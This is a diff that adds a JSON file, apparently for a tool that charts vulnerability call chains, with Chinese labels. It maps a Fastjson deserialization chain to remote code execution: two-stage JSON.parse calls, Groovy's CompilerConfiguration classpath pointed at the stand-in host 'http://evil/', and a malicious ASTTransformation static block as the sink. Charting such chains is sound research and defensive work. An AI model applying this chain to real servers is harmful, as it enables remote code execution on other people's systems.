@@ -1,0 +1,66 @@
+{
+  "entry": "JSON.parse JSON.parse",
+  "sink": "Groovy 编译加载远程类执行",
+  "nodes": [
+    {
+      "id": "n1",
+      "layer": 0,
+      "type": "entry",
+      "title": "入口 parse",
+      "className": "com.alibaba.fastjson.JSON",
+      "method": "parse",
+      "desc": "两段请求：先缓存，再触发。",
+      "params": [],
+      "code": "JSON.parse(text1); JSON.parse(text2);",
+      "next": [
+        "n2"
+      ]
+    },
+    {
+      "id": "n2",
+      "layer": 2,
+      "type": "check",
+      "title": "缓存 CompilationFailedException",
+      "className": "java.lang.Exception",
+      "method": "<init>",
+      "desc": "缓存异常类以便后续引用。",
+      "params": [],
+      "code": "new org.codehaus.groovy.control.CompilationFailedException(...);",
+      "next": [
+        "n3"
+      ]
+    },
+    {
+      "id": "n3",
+      "layer": 3,
+      "type": "gadget",
+      "title": "配置 classpathList 远程类",
+      "className": "org.codehaus.groovy.control.CompilerConfiguration",
+      "method": "setClasspathList",
+      "desc": "让 Groovy 从远程 HTTP 加载类。",
+      "params": [
+        {
+          "name": "classpathList",
+          "value": "http://evil/",
+          "desc": "恶意类地址"
+        }
+      ],
+      "code": "config.setClasspathList(\"http://evil/\");",
+      "next": [
+        "n4"
+      ]
+    },
+    {
+      "id": "n4",
+      "layer": 5,
+      "type": "sink",
+      "title": "ASTTransformation 静态块执行",
+      "className": "org.codehaus.groovy.transform.ASTTransformation",
+      "method": "visit",
+      "desc": "编译时加载并执行恶意 Transformation。",
+      "params": [],
+      "code": "// 加载 META-INF/services 中的 ASTTransformation -> static{}",
+      "next": []
+    }
+  ]
+}
